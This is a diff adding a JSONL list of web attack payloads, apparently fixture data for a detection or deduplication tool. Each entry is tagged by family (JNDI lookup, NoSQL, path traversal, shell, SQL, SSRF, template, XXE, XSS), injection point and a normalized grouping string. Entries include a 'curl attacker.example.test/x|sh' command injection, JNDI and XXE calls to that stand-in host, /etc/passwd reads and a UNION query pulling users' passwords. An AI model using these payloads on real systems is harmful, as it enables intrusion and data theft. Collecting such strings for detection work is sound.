@@ -1,0 +1,35 @@
+{"value": "${${lower:j}ndi:${lower:l}dap://attacker.example.test/a}", "family": "lookup", "where": "header", "group": "${${lower:j}ndi:${lower:l}dap://attacker"}
+{"value": "${jndi:ldap://attacker.example.test/a}", "family": "lookup", "where": "header", "group": "${jndi:ldap://attacker.example.test/a}"}
+{"value": "{\"user\": \"admin\", \"pass\": {\"$ne\": null}}", "family": "nosql", "where": "body", "group": "{\"user\": \"admin\", \"pass\": {\"$ne\": null}}"}
+{"value": "../../../../etc/passwd", "family": "path", "where": "query", "group": "../../../../etc/passwd"}
+{"value": "%2e%2e%2f%2e%2e%2fetc%2fpasswd", "family": "path", "where": "query", "group": "../../etc/passwd"}
+{"value": "....//....//etc/passwd", "family": "path", "where": "query", "group": "..//....//etc/passwd"}
+{"value": "%252e%252e%252fetc%252fpasswd", "family": "path", "where": "query", "group": "../etc/passwd"}
+{"value": "file:///etc/passwd", "family": "path", "where": "query", "group": "file:///etc/passwd"}
+{"value": "a.png && curl http://attacker.example.test/x|sh", "family": "shell", "where": "form", "group": "&& curl http://attacker.example.test/x|s"}
+{"value": "8.8.8.8; cat /etc/passwd", "family": "shell", "where": "query", "group": "; cat /etc/passwd"}
+{"value": "8.8.8.8;c''at${IFS}/etc/passwd", "family": "shell", "where": "query", "group": ";c''at${ifs}/etc/passwd"}
+{"value": "8.8.8.8 | id", "family": "shell", "where": "query", "group": "| id"}
+{"value": "x' AND SLEEP(5)--", "family": "sql", "where": "query", "group": "' and sleep(0)--"}
+{"value": "1' OR '1'='1", "family": "sql", "where": "query", "group": "' or '0'='0"}
+{"value": "1%2527%2520OR%25201%253D1", "family": "sql", "where": "query", "group": "' or 0=0"}
+{"value": "1' OR 1=1 -- -", "family": "sql", "where": "query", "group": "' or 0=0 -- -"}
+{"value": "sleep(5000)", "family": "sql", "where": "query", "group": "(0)"}
+{"value": "1 AND 1=CONVERT(int,(SELECT @@version))", "family": "sql", "where": "query", "group": "(int,(select @@version))"}
+{"value": "1 uNiOn sElEcT 1,2,3", "family": "sql", "where": "query", "group": "0 union select 0,0,0"}
+{"value": "1 UNION SELECT username,password FROM users--", "family": "sql", "where": "query", "group": "0 union select username,password from us"}
+{"value": "1/**/UNION/**/SELECT/**/NULL,NULL", "family": "sql", "where": "query", "group": "0/**/union/**/select/**/null,null"}
+{"value": "http://2130706433/", "family": "ssrf", "where": "query", "group": "http://T/"}
+{"value": "http://[::1]/admin", "family": "ssrf", "where": "query", "group": "http://[::0]/admin"}
+{"value": "http://localhost:6379/", "family": "ssrf", "where": "query", "group": "http://localhost:0/"}
+{"value": "{{config.__class__.__init__.__globals__}}", "family": "template", "where": "query", "group": "{{config.__class__.__init__.__globals__}"}
+{"value": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % d SYSTEM \"http://attacker.example.test/e.dtd\">%d;]><r/>", "family": "xml", "where": "body", "group": "<?xml version=\"0.0\"?><!doctype r [<!enti"}
+{"value": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>", "family": "xml", "where": "body", "group": "<?xml version=\"0.0\"?><!doctype r [<!enti"}
+{"value": "javascript:alert(1)", "family": "xss", "where": "query", "group": "(0)"}
+{"value": "<body onpageshow=alert(1)>", "family": "xss", "where": "query", "group": "<body onpageshow=alert(0)>"}
+{"value": "<details open ontoggle=alert(1)>", "family": "xss", "where": "form", "group": "<details open ontoggle=alert(0)>"}
+{"value": "<iframe srcdoc='&lt;script&gt;alert(1)&lt;/script&gt;'>", "family": "xss", "where": "query", "group": "<iframe srcdoc='&lt;script&gt;alert(0)&l"}
+{"value": "<img src=x onerror=alert(1)>", "family": "xss", "where": "query", "group": "<img src=x onerror=alert(0)>"}
+{"value": "%3CScRiPt%3Ealert(1)%3C/sCrIpT%3E", "family": "xss", "where": "query", "group": "<script>alert(0)</script>"}
+{"value": "<script>alert(1)</script>", "family": "xss", "where": "query", "group": "<script>alert(0)</script>"}
+{"value": "<svg/onload=alert(1)>", "family": "xss", "where": "query", "group": "<svg/onload=alert(0)>"}
